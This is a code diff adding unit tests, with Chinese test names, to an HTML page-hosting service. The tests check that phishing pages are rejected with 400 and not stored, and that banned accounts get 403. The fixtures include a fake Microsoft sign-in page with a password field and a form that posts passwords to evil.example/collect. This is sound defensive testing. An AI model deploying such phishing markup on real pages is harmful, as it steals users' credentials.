@@ -165,6 +165,22 @@ describe("createUpload — 匿名", () => {
     const res = await createUpload(baseUpload({ bucket: undefined, content: "<p>ok</p>" }));
     expect(res.url).toMatch(/^\/p\//);
   });
+
+  it("钓鱼内容 → 400，且不写入 R2（先拦截再发布）", async () => {
+    const bucket = makeBucket();
+    await expect(
+      createUpload(
+        baseUpload({
+          bucket,
+          content: `<h1>Payment Notification_PDF</h1>
+            <p>Sign in with Microsoft Email. Please enter your details.</p>
+            <input type="yy" placeholder="Password">
+            <script src="https://l2.io/ip.js"></script>`,
+        }),
+      ),
+    ).rejects.toMatchObject({ status: 400 });
+    expect(bucket.put).not.toHaveBeenCalled();
+  });
 });
 
 describe("createUpload — 登录用户", () => {
@@ -178,6 +194,18 @@ describe("createUpload — 登录用户", () => {
     await expect(
       createUpload(baseUpload({ user, d1: undefined, title: "t", content: "x" }))
     ).rejects.toMatchObject({ status: 503 });
+  });
+
+  it("被禁用账号 → 403", async () => {
+    await expect(
+      createUpload(
+        baseUpload({
+          user: { ...user, role: "banned" },
+          title: "t",
+          content: "<p>x</p>",
+        }),
+      ),
+    ).rejects.toMatchObject({ status: 403 });
   });
 
   it("未超配额、未超尺寸 → 落库且不扣分", async () => {
@@ -350,6 +378,19 @@ describe("updateOwnPage", () => {
     bucket.get.mockResolvedValue({});
     await updateOwnPage(baseUpdate({ bucket, content: "<p>new</p>" }));
     expect(putHtml).toHaveBeenCalledWith(bucket, "p1/index.html", "<p>new</p>");
+  });
+
+  it("把页面内容替换成钓鱼页 → 400，且不写 R2", async () => {
+    const bucket = makeBucket();
+    await expect(
+      updateOwnPage(
+        baseUpdate({
+          bucket,
+          content: `<form action="https://evil.example/collect"><input type="password"></form>`,
+        }),
+      ),
+    ).rejects.toMatchObject({ status: 400 });
+    expect(putHtml).not.toHaveBeenCalled();
   });
 
   it("内容超过 5MB → 扣尺寸费", async () => {
